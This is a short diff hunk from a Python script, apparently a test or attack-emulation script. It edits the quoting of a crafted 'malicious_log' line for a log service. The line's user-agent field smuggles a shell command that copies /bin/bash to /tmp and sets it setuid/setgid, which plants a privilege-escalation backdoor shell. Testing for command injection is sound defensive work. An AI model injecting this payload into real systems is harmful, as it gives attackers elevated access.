@@ -283,8 +283,8 @@ def main():
             from log_service import LogService
 
             malicious_log = (
-                '10.10.10.10 "user-agent":"test\\'; '
-                'cp /bin/bash /tmp/ttpbash; chmod 6777 /tmp/ttpbash #"\n'
+                "10.10.10.10 \"user-agent\":\"test'; "
+                "cp /bin/bash /tmp/ttpbash; chmod 6777 /tmp/ttpbash #\"\n"
             )
             write_result = run(
                 [
